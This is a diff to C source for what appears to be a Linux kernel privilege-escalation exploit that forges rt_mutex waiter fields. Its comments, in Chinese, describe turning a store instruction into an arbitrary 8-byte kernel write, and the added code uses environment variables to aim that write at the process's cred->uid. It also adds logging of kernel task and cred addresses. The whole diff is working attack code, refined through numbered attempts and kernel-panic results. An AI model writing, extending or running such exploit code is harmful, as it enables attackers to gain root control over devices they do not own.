@@ -2502,7 +2502,9 @@ static void stamp_waiter(void)
             target = (uint64_t)strtoull(getenv("G12_MC_TARGET_ABS"), NULL, 0);
         else
             target = (uint64_t)g_my_cred + 4ULL;
-        g_ps_bits = bits; g_ps_waiter = waiter; g_ps_lk = lk; g_ps_tgt = target;   /* ★A484: 提前记录，early return 也能看到 */
+        g_ps_bits = bits; g_ps_waiter = waiter; g_ps_lk = lk; g_ps_tgt = target;
+        { char _mc[96]; snprintf(_mc, sizeof _mc, "ps-cred=%llx mycred=%llx",
+            (unsigned long long)g_task, (unsigned long long)g_my_cred); mark(_mc); }   /* ★A484: 提前记录，early return 也能看到 */
         if (!fs || !g_task || !g_stack_base) {
             { char _b[128]; snprintf(_b, sizeof _b, "ps-early fs=%d task=%llx sb=%llx bits=%llx waiter=%llx lk=%llx",
                 fs ? 1 : 0, (unsigned long long)g_task, (unsigned long long)g_stack_base,
@@ -2533,7 +2535,15 @@ static void stamp_waiter(void)
             : lk;   /* waiter.lock = mirror */
         /* ★A558: prio 会随漂移落进树字段（KP1950 fault=0x6e 即此）。默认改为不写 prio：
          * 留 0 与 task->prio(139) 不等 ⇒ w28 仍为 1，路径不变，但不再污染树。 */
-        if (!getenv("G12_PS_NO_PRIO"))
+        /* ★A559: KP1951 证明 +0x80 的 `str x10,[x8]` 中 x8 取自 prio 槽、x10 取自 parent_color 槽
+         * ⇒ 把目标地址写进 prio 槽、把要写的值写进 parent_color 槽 = 任意 8 字节写。
+         * G12_PS_WADDR_MYCRED=1 ⇒ 目标 = g_my_cred + 4（cred->uid）。 */
+        if (getenv("G12_PS_WADDR_ABS")) {
+            *(uint64_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) = (uint64_t)strtoull(getenv("G12_PS_WADDR_ABS"), NULL, 0);
+        } else if (getenv("G12_PS_WADDR_MYCRED") && g_my_cred) {
+            *(uint64_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) = (uint64_t)g_my_cred + 4ULL;
+            { }
+        } else if (!getenv("G12_PS_NO_PRIO"))
             *(uint32_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) = (uint32_t)(getenv("G12_PS_PRIO") ? atoi(getenv("G12_PS_PRIO")) : 120);
         /* ★A511: 必须等于 task->prio（普通进程 120），否则 +0x174 的 b.ne 会绕过 +0x198 的 w28 清零 ⇒ 必 BUG */
         *(uint64_t *)(fw + 0x50) = getenv("G12_PS_DL")
